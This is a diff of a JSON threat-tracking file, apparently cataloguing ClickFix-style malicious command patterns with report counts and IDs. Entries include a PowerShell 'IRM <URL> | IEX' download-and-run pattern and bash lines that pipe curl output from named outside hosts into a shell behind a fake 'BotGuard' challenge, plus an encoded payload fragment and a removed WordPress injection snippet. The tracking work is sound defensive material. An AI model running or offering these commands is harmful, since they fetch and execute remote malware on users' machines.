@@ -169,12 +169,10 @@
   {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 4,
-    "ReportCount": 201,
-    "FirstSeen": "2026-12-01T18:58:32.749000+00:00",
+    "ReportCount": 199,
+    "FirstSeen": "2026-12-01T19:12:25.754000+00:00",
     "LastSeen": "2026-12-08T14:59:48.984000+00:00",
     "ReportIds": [
-      "cmx528h9p01sz0omlbgs16gna",
-      "cmx52bosg01ur0oml5vggjshu",
       "cmx52qc0901w20omluv45zmav",
       "cmx52uzy801zv0omlqp24qnn2",
       "cmx53e179023h0oml0ookq0ug",
@@ -552,19 +550,6 @@
     ]
   },
   {
-    "Pattern": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '87o6euix.artoftheseas.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-12-01T19:01:08.401000+00:00",
-    "LastSeen": "2026-12-01T19:01:08.401000+00:00",
-    "ReportIds": [
-      "cmx52btce01vg0omlm96301nj"
-    ],
-    "PayloadExamples": [
-      "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '87o6euix[.]artoftheseas[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
-    ]
-  },
-  {
     "Pattern": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'hy09jzch.bulanimlek.fun/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
     "DistinctPayloadCount": 1,
     "ReportCount": 1,
@@ -679,19 +664,6 @@
     ],
     "PayloadExamples": [
       "ClickFix Win+R instruction: ...rV6Xj1mGflAdHLIxOPyCCRuvGb1TH1tZg79p2tKrnmBKJJ14ArRNGbLt/vu5rEJa7j0X6uxf9zuOV68kaMxTEOwvZTy5SjtY1JvPuNdqmHryyw9y6qHdyVKB2EjSnF5sjY/G+W+99hqteqKKjqM6IbwIN+RsqYNsvjmciBMfm9ySD2kaE74q9osV2N0Xpbzqcuwr32jpd3rPvCM73U+iik4jq1QInvbVKQyGjU+6LInGO0lp5np5/9eePkYOMEwMsgE5bOZsrg8ZuOaryngzOU7LVAoJciiEmFlygU1Jk8wvKzwNU..."
-    ]
-  },
-  {
-    "Pattern": "Hex/obfuscated IP delivery: ...adding-top: 0px;\">// 8r_p0 if(!defined('ABSPATH'))return; $cfg=array( 'stub'=>'/mnt/web013/e1/58/51191458/htdocs/STRATO-apps/wordpress_01/app/wp-content/plugins/hseo/hseo.php', 'ctrl'=>'// 8r_p0', 'vis'=...",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-12-01T19:00:27.751000+00:00",
-    "LastSeen": "2026-12-01T19:00:27.751000+00:00",
-    "ReportIds": [
-      "cmx52axzo01u50omlmia7z263"
-    ],
-    "PayloadExamples": [
-      "Hex/obfuscated IP delivery: ...adding-top: 0px;\">// 8r_p0 if(!defined('ABSPATH'))return; $cfg=array( 'stub'=>'/mnt/web013/e1/58/51191458/htdocs/STRATO-apps/wordpress_01/app/wp-content/plugins/hseo/hseo.php', 'ctrl'=>'// 8r_p0', 'vis'=..."
     ]
   },
   {
